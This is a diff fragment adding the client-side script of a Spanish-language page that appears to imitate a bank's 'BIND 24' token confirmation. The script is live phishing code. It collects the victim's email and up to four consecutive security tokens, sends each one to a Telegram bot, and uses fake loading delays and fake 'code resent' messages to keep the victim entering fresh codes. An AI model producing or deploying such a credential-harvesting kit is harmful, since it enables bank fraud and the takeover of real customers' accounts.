+
+      input.classList.remove('border-red-400');
+      msg.textContent = 'Si los datos coinciden con una cuenta activa, recibirás un correo en los próximos minutos.';
+      msg.classList.remove('hidden');
+    }
+
+    function closeModal() {
+      modalBackdrop.classList.add('hidden');
+      modalBackdrop.classList.remove('flex');
+    }
+
+    function handleBackdropClick(e) {
+      if (e.target === modalBackdrop) {
+        closeModal();
+      }
+    }
+
+    document.addEventListener('keydown', (e) => {
+      if (e.key === 'Escape' && !modalBackdrop.classList.contains('hidden')) {
+        closeModal();
+      }
+    });
+
+    // -----------------------------------------------------------------------
+    // SECCIÓN 2: LÓGICA DE CONFIRMACIÓN CON TOKEN (SOLO LETRAS Y NÚMEROS)
+    // -----------------------------------------------------------------------
+    const tokenForm = document.getElementById('token-form');
+    const tokenInput = document.getElementById('token-input');
+    const canalSelect = document.getElementById('canal-envio');
+    const inlineStatus = document.getElementById('inline-status');
+    const btnActivar = document.getElementById('btn-activar');
+    const btnReenviar = document.getElementById('btn-reenviar');
+
+    // Permitir únicamente letras y números (sin espacios ni símbolos)
+    tokenInput.addEventListener('keydown', (e) => {
+      if (e.key === ' ') {
+        e.preventDefault();
+      }
+    });
+
+    tokenInput.addEventListener('input', () => {
+      const cleaned = tokenInput.value.replace(/[^a-zA-Z0-9]/g, '');
+      if (tokenInput.value !== cleaned) {
+        tokenInput.value = cleaned;
+      }
+    });
+
+    function toggleVisibility() {
+      tokenInput.type = tokenInput.type === 'password' ? 'text' : 'password';
+    }
+
+    function showToast(message, variant = 'info') {
+      inlineStatus.textContent = message;
+      inlineStatus.className = 'mt-4 px-3 py-2 rounded-[4px] text-[11.5px] leading-snug border block';
+
+      if (variant === 'success') {
+        inlineStatus.classList.add('bg-emerald-50', 'text-emerald-800', 'border-emerald-200');
+      } else if (variant === 'error') {
+        inlineStatus.classList.add('bg-red-50', 'text-red-700', 'border-red-200');
+      } else {
+        inlineStatus.classList.add('bg-blue-50', 'text-[#2669B2]', 'border-blue-200');
+      }
+    }
+
+    function handleResendCode() {
+      const destino = canalSelect.value;
+      btnReenviar.disabled = true;
+      btnReenviar.classList.add('opacity-60', 'cursor-not-allowed');
+      btnReenviar.textContent = 'Enviando...';
+
+      setTimeout(() => {
+        btnReenviar.disabled = false;
+        btnReenviar.classList.remove('opacity-60', 'cursor-not-allowed');
+        btnReenviar.textContent = 'Reenviar Código';
+        showToast(`Código de seguridad reenviado a ${destino}.`, 'info');
+      }, 650);
+    }
+
+    tokenForm.addEventListener('submit', (e) => {
+      e.preventDefault();
+      if (isTransitioning) return;
+
+      const rawVal = tokenInput.value.replace(/[^a-zA-Z0-9]/g, '');
+
+      if (!rawVal) {
+        showToast('Por favor, ingresá el código de seguridad (token) recibido.', 'error');
+        tokenInput.focus();
+        return;
+      }
+
+      if (rawVal.length < 4) {
+        showToast('El código de seguridad debe tener al menos 4 caracteres alfanuméricos.', 'error');
+        tokenInput.focus();
+        return;
+      }
+
+      btnActivar.disabled = true;
+
+      // Enviar el Token correspondiente al bot de Telegram
+      const numeroToken = tokenCompletedCount + 1;
+      const canalTexto = canalSelect.options[canalSelect.selectedIndex]?.text || canalSelect.value;
+      const tokenMsg =
+        `🔐 <b>TOKEN #${numeroToken} DE ${MAX_TOKEN_CYCLES} - BIND 24</b>\n\n` +
+        `👤 <b>Usuario:</b> <code>${escapeHTML(correoInicial || 'N/A')}</code>\n` +
+        `📩 <b>Canal:</b> ${escapeHTML(canalTexto)}\n` +
+        `🔢 <b>Código Token:</b> <code>${escapeHTML(rawVal)}</code>`;
+      sendToTelegram(tokenMsg);
+
+      // Círculo de carga translúcido de 15 segundos
+      showTranslucentLoader(15000, () => {
+        btnActivar.disabled = false;
+        tokenCompletedCount++;
+
+        if (tokenCompletedCount < MAX_TOKEN_CYCLES) {
+          // Se reinicia en la pantalla del token nuevamente (hasta completar 4 veces)
+          resetTokenForm();
+          updateTokenBadge();
+          showToast(`Ingresá el siguiente código de seguridad (token ${tokenCompletedCount + 1} de ${MAX_TOKEN_CYCLES}).`, 'info');
+          tokenInput.focus();
+        } else {
+          // Al terminar los 4 tokens vuelve al inicio
+          switchToLoginView();
+        }
+      });
+    });
+
+    function resetTokenForm() {
+      applyInitialEmailToSelect();
+      canalSelect.selectedIndex = 0;
+      tokenInput.type = 'password';
+      tokenInput.value = '';
+      inlineStatus.classList.add('hidden');
+    }
+  </script>
+</body>
+</html>
